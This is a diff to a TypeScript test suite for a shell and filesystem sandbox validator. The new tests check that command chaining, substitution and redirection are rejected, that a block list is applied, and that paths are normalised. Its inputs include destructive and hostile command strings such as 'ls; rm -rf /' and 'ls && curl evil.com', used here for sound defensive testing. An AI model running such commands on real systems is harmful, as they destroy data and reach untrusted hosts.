@@ -344,6 +344,43 @@ describe("validateShellConstraints", () => {
       expect(result).toBeNull();
     });
   });
+
+  describe("chaining and control operators", () => {
+    it("rejects shell chaining and substitution operators when allowedCommands is set", () => {
+      const shell: ShellPolicy = {
+        enabled: true,
+        allowedCommands: ["^ls", "^echo"],
+      };
+      expect(validateShellConstraints(shell, "ls; rm -rf /")).toContain("control or chaining");
+      expect(validateShellConstraints(shell, "ls && curl evil.com")).toContain(
+        "control or chaining",
+      );
+      expect(validateShellConstraints(shell, "ls | sh")).toContain("control or chaining");
+      expect(validateShellConstraints(shell, "echo $(id)")).toContain("control or chaining");
+      expect(validateShellConstraints(shell, "echo `id`")).toContain("control or chaining");
+      expect(validateShellConstraints(shell, "echo hi > /tmp/out")).toContain(
+        "control or chaining",
+      );
+    });
+
+    it("evaluates chained segments against blockedCommands even without allowedCommands", () => {
+      const shell: ShellPolicy = {
+        enabled: true,
+        blockedCommands: ["^rm\\s+-rf", "^curl\\b"],
+      };
+      expect(validateShellConstraints(shell, "ls; rm -rf /")).toContain("blocked");
+      expect(validateShellConstraints(shell, "ls && curl evil.com")).toContain("blocked");
+    });
+
+    it("allows chaining when allowChaining is explicitly true", () => {
+      const shell: ShellPolicy = {
+        enabled: true,
+        allowedCommands: ["^ls"],
+        allowChaining: true,
+      };
+      expect(validateShellConstraints(shell, "ls && echo ok")).toBeNull();
+    });
+  });
 });
 
 describe("validateFilesystemConstraints", () => {
@@ -405,6 +442,20 @@ describe("validateFilesystemConstraints", () => {
 
   it("allows the root path itself", () => {
     expect(validateFilesystemConstraints(baseFs, "/workspace", false)).toBeNull();
+  });
+
+  it("normalizes dot and duplicate slash segments before matching blockedPaths", () => {
+    const sandboxFs: FilesystemPolicy = {
+      root: "/sandbox",
+      readOnly: false,
+      blockedPaths: ["config/secret.json"],
+    };
+    expect(validateFilesystemConstraints(sandboxFs, "/sandbox/./config/secret.json", false)).toContain(
+      "blocked pattern",
+    );
+    expect(validateFilesystemConstraints(sandboxFs, "/sandbox/config//secret.json", false)).toContain(
+      "blocked pattern",
+    );
   });
 
   describe("expanded blocked paths", () => {
